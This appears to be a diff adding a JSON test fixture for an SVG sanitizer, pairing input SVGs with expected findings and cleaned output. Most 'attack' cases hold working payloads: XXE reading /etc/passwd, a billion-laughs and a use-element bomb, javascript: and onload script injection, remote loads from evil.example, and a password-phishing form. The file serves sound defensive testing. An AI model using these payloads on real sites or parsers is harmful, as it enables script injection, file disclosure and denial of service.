@@ -1,0 +1,1048 @@
+{
+  "cases": [
+    {
+      "name": "attack:billion-laughs",
+      "input": "<?xml version='1.0'?><!DOCTYPE svg [<!ENTITY lol0 'lol9'><!ENTITY lol1 '&lol0;&lol0;&lol0;&lol0;&lol0;&lol0;&lol0;&lol0;&lol0;&lol0;'><!ENTITY lol2 '&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;'><!ENTITY lol3 '&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;'><!ENTITY lol4 '&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;'><!ENTITY lol5 '&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;'><!ENTITY lol6 '&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;'><!ENTITY lol7 '&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;'><!ENTITY lol8 '&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;'>]><svg xmlns=\"http://www.w3.org/2000/svg\"><text>&lol8;</text></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: entity declaration (XXE or entity expansion)"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "entity declaration (XXE or entity expansion)"
+      }
+    },
+    {
+      "name": "attack:css-escape",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>rect { fill: \\75 rl(https://evil.example/e.svg#p) }</style><rect width='9' height='9'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<style> url(https://evil.example/e.svg#p)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<style> url(https://evil.example/e.svg#p)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"9\" height=\"9\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:css-font",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>@font-face { font-family: x; src: url(https://evil.example/f.woff2) }</style><text font-family='x'>Hi</text></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<style> @font-face"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<style> @font-face"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><text font-family=\"x\">Hi</text></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:css-import",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>@import url('https://evil.example/x.css');</style></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<style> @import"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<style> @import"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:data-html-href",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href='data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='><rect width='10' height='10'/></a></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<a> href 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<a> href 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><rect width=\"10\" height=\"10\" /></a></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:external-image",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><image href='https://evil.example/track.png' width='10' height='10'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<image> href 'https://evil.example/track.png'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<image> href 'https://evil.example/track.png'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><image width=\"10\" height=\"10\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:feimage",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><filter id='f'><feImage href='https://evil.example/f.png'/></filter><rect width='10' height='10' filter='url(#f)'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <feImage>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <feImage>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><filter id=\"f\" /><rect width=\"10\" height=\"10\" filter=\"url(#f)\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:fill-url-external",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='9' height='9' fill='url(https://evil.example/g.svg#g)'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> fill url(https://evil.example/g.svg#g)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> fill url(https://evil.example/g.svg#g)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"9\" height=\"9\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:foreignobject",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><foreignObject width='200' height='100'><body xmlns='http://www.w3.org/1999/xhtml'><form action='https://evil.example/login'><input name='password'/></form></body></foreignObject></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <foreignObject>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <foreignObject>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:js-href",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href='javascript:alert(1)'><rect width='10' height='10'/></a></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<a> href 'javascript:alert(1)'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<a> href 'javascript:alert(1)'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><rect width=\"10\" height=\"10\" /></a></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:js-xlink-obfuscated",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href='&#106;ava&#x09;script&#58;alert(1)'><rect width='10' height='10'/></a></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<a> href 'java\\tscript:alert(1)'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<a> href 'java\\tscript:alert(1)'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><rect width=\"10\" height=\"10\" /></a></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:onload",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload='alert(1)'><rect width='10' height='10'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<svg> handler onload"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<svg> handler onload"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"10\" height=\"10\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:prefixed-handler",
+      "input": "<svg:svg xmlns:svg='http://www.w3.org/2000/svg'><svg:rect width='9' height='9' onmouseover='alert(1)'/></svg:svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> handler onmouseover"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> handler onmouseover"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"9\" height=\"9\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:script",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><script>alert(1)</script><rect width='10' height='10'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <script>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <script>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"10\" height=\"10\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:script-src",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><script xlink:href='https://evil.example/x.js'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <script>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <script>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:smil-animate-xlink",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href='#'><animate attributeName='xlink:href' values='javascript:alert(1)'/><rect width='9' height='9'/></a></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<animate> animates xlink:href"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<animate> animates xlink:href"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"#\"><rect width=\"9\" height=\"9\" /></a></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:smil-set-href",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><set attributeName='href' to='javascript:alert(1)'/><rect width='9' height='9'/></a></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<set> animates href"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<set> animates href"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><rect width=\"9\" height=\"9\" /></a></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:style-attr-url",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='9' height='9' style='fill:url(https://evil.example/p.svg#p)'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> style url(https://evil.example/p.svg#p)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> style url(https://evil.example/p.svg#p)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"9\" height=\"9\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:use-data-svg",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use href='data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIGlkPSJ4Ij48c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+PC9zdmc+#x'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<use> href 'data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<use> href 'data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:use-external",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use href='https://evil.example/sprite.svg#a'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<use> href 'https://evil.example/sprite.svg#a'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<use> href 'https://evil.example/sprite.svg#a'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:xhtml-iframe",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><iframe xmlns='http://www.w3.org/1999/xhtml' src='https://evil.example/'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <iframe> (http://www.w3.org/1999/xhtml)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <iframe> (http://www.w3.org/1999/xhtml)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:xml-stylesheet",
+      "input": "<?xml-stylesheet href='https://evil.example/s.css'?><svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='9' height='9'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "processing instruction <?xml-stylesheet href='https://evil.example/s.css'?>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "processing instruction <?xml-stylesheet href='https://evil.example/s.css'?>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"9\" height=\"9\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "attack:xxe",
+      "input": "<?xml version='1.0'?><!DOCTYPE svg [<!ENTITY x SYSTEM 'file:///etc/passwd'>]><svg xmlns=\"http://www.w3.org/2000/svg\"><text>&x;</text></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: entity declaration (XXE or entity expansion)"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "entity declaration (XXE or entity expansion)"
+      }
+    },
+    {
+      "name": "benign",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" viewBox=\"0 0 64 64\" role=\"img\" aria-labelledby=\"t\">\n  <title id=\"t\">Example mark</title>\n  <!-- the gradient ids are read by a script -->\n  <style>\n    .ink { fill: #123456; }\n    @media (prefers-color-scheme: dark) { .ink { fill: #fedcba; } }\n  </style>\n  <defs>\n    <linearGradient id=\"bg-start\"><stop offset=\"0\" stop-color=\"#fff\"/><stop offset=\"1\" stop-color=\"currentColor\"/></linearGradient>\n    <circle id=\"dot\" r=\"4\"/>\n  </defs>\n  <rect class=\"ink\" width=\"64\" height=\"64\" rx=\"12\" fill=\"url(#bg-start)\"/>\n  <use href=\"#dot\" x=\"32\" y=\"32\"/>\n  <a href=\"https://example.org/\"><path d=\"M8 8h8v8z\" fill=\"currentColor\"/></a>\n</svg>\n",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 64 64\" role=\"img\" aria-labelledby=\"t\">\n  <title id=\"t\">Example mark</title>\n  <!-- the gradient ids are read by a script -->\n  <style>\n    .ink { fill: #123456; }\n    @media (prefers-color-scheme: dark) { .ink { fill: #fedcba; } }\n  </style>\n  <defs>\n    <linearGradient id=\"bg-start\"><stop offset=\"0\" stop-color=\"#fff\" /><stop offset=\"1\" stop-color=\"currentColor\" /></linearGradient>\n    <circle id=\"dot\" r=\"4\" />\n  </defs>\n  <rect class=\"ink\" width=\"64\" height=\"64\" rx=\"12\" fill=\"url(#bg-start)\" />\n  <use href=\"#dot\" x=\"32\" y=\"32\" />\n  <a href=\"https://example.org/\"><path d=\"M8 8h8v8z\" fill=\"currentColor\" /></a>\n</svg>\n",
+        "error": null
+      }
+    },
+    {
+      "name": "dos:huge-size",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" width='100000000' height='100000000'><rect width='100%' height='100%'/></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: size over 16384 px (100000000 x 100000000)"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "size over 16384 px (100000000 x 100000000)"
+      }
+    },
+    {
+      "name": "dos:use-bomb",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><defs><rect id='a0' width='1' height='1'/><g id='a1'><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/><use href=\"#a0\"/></g><g id='a2'><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/><use href=\"#a1\"/></g><g id='a3'><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/><use href=\"#a2\"/></g><g id='a4'><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/><use href=\"#a3\"/></g><g id='a5'><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/><use href=\"#a4\"/></g><g id='a6'><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/><use href=\"#a5\"/></g><g id='a7'><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/><use href=\"#a6\"/></g></defs><use href='#a7'/></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: <use> expands to over 10000 elements"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "<use> expands to over 10000 elements"
+      }
+    },
+    {
+      "name": "parity:a-schemes",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href='HTTPS://example.org/'/><a href='mailto:a@example.org'/><a href=' java\tscript:x'/><a href='ftp://example.org/'/><rect href='https://example.org/' width='1'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<a> href ' java script:x'",
+          "<a> href 'ftp://example.org/'",
+          "<rect> href 'https://example.org/'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<a> href ' java script:x'",
+          "<a> href 'ftp://example.org/'",
+          "<rect> href 'https://example.org/'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"HTTPS://example.org/\" /><a href=\"mailto:a@example.org\" /><a /><a /><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:animate-ok-and-bad",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='1'><animate attributeName='opacity' values='0;1' dur='1s'/><set attributeName='onclick' to='x'/><animate attributeName='STYLE'/></rect></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<set> animates onclick",
+          "<animate> animates STYLE"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<set> animates onclick",
+          "<animate> animates STYLE"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\"><animate attributeName=\"opacity\" values=\"0;1\" dur=\"1s\" /></rect></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:attribute-names",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" data-x='1' aria-label='a' ONCLICK='x' foo='1' Data-y='2'><rect width='1' onFocus='y'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<svg> handler ONCLICK",
+          "<svg> attribute foo",
+          "<svg> attribute Data-y",
+          "<rect> handler onFocus"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<svg> handler ONCLICK",
+          "<svg> attribute foo",
+          "<svg> attribute Data-y",
+          "<rect> handler onFocus"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" data-x=\"1\" aria-label=\"a\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:comments-everywhere",
+      "input": "<!-- before --><svg xmlns=\"http://www.w3.org/2000/svg\"><!-- in --><g><!-- deep --></g></svg><!-- after -->",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><!-- in --><g><!-- deep --></g></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:crlf",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\">\r\n<text>a\r\nb</text>\r\n</svg>\r\n",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\">\n<text>a\nb</text>\n</svg>\n",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:css-comment-and-local",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>/* url(https://evil.example/c) */ .a { fill: url( '#g' ) } .b { fill: url(\"#h\") }</style><rect class='a' width='1'/></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>/* url(https://evil.example/c) */ .a { fill: url( '#g' ) } .b { fill: url(\"#h\") }</style><rect class=\"a\" width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:css-expression",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='1' style='width: Expression (alert(1))'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> style expression ("
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> style expression ("
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:css-hex-escape-import",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>@\\69 mport 'x.css';</style></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<style> @import"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<style> @import"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:css-quoted-remote",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='1' style='fill:url(\"https://evil.example/q\")'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> style url(https://evil.example/q)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> style url(https://evil.example/q)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:editor-nested",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:inkscape='http://www.inkscape.org/namespaces/inkscape' inkscape:version='1.3' xmlns:x='urn:x'><x:wrap><rect width='1'/></x:wrap><metadata><x:y/></metadata><g inkscape:label='L' x:z='1'><rect width='2'/></g></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<svg> attribute {http://www.inkscape.org/namespaces/inkscape}version",
+          "element <wrap> (urn:x)",
+          "metadata <metadata>",
+          "<g> attribute {http://www.inkscape.org/namespaces/inkscape}label",
+          "<g> attribute {urn:x}z"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<svg> attribute {http://www.inkscape.org/namespaces/inkscape}version",
+          "element <wrap> (urn:x)",
+          "metadata <metadata>",
+          "<g> attribute {http://www.inkscape.org/namespaces/inkscape}label",
+          "<g> attribute {urn:x}z"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g><rect width=\"2\" /></g></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:empty-after-removal",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g><script>x</script></g><g>\n</g></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <script>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <script>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g /><g>\n</g></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:entity-in-comment",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><!-- <!ENTITY x 'y'> --></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: entity declaration (XXE or entity expansion)"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "entity declaration (XXE or entity expansion)"
+      }
+    },
+    {
+      "name": "parity:escapes",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><text x='1&#9;2' y='a\tb\nc' class='&lt;&gt;&amp;&quot;'>a &amp; &lt; &gt; \" ' <![CDATA[x<y&z]]></text><desc>&#10;line&#13;</desc></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><text x=\"1&#09;2\" y=\"a b c\" class=\"&lt;&gt;&amp;&quot;\">a &amp; &lt; &gt; \" ' x&lt;y&amp;z</text><desc>\nline\r</desc></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:filter-url-attr",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='1' filter='url(https://evil.example/f#x)' mask='url(#m)' clip-path=' url(#c)'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<rect> filter url(https://evil.example/f#x)"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<rect> filter url(https://evil.example/f#x)"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\" mask=\"url(#m)\" clip-path=\" url(#c)\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:html-root",
+      "input": "<html xmlns='http://www.w3.org/1999/xhtml'><body/></html>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: root is {http://www.w3.org/1999/xhtml}html, not an SVG <svg>"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "root is {http://www.w3.org/1999/xhtml}html, not an SVG <svg>"
+      }
+    },
+    {
+      "name": "parity:image-data",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><image href=' data:image/PNG;base64,iVBO\n Rw0K== ' width='1'/><image href='data:image/gif;base64,R0lG' width='1'/><image href='data:image/svg+xml,x'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<image> href 'data:image/svg+xml,x'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<image> href 'data:image/svg+xml,x'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><image href=\" data:image/PNG;base64,iVBO  Rw0K== \" width=\"1\" /><image href=\"data:image/gif;base64,R0lG\" width=\"1\" /><image /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:long-href",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use href='https://evil.example/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<use> href 'https://evil.example/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<use> href 'https://evil.example/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><use /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:nested-svg-switch",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><svg x='1'><rect width='1'/></svg><switch><foreignObject><p>x</p></foreignObject><text systemLanguage='en'>t</text></switch></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <foreignObject>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <foreignObject>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><svg x=\"1\"><rect width=\"1\" /></svg><switch><text systemLanguage=\"en\">t</text></switch></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:no-namespace-root",
+      "input": "<svg><rect width='1'/></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: root is svg, not an SVG <svg>"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "root is svg, not an SVG <svg>"
+      }
+    },
+    {
+      "name": "parity:non-ascii",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><title>Привіт ✓</title><a href='https://приклад.укр/'/><use href='héllo'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<use> href 'héllo'"
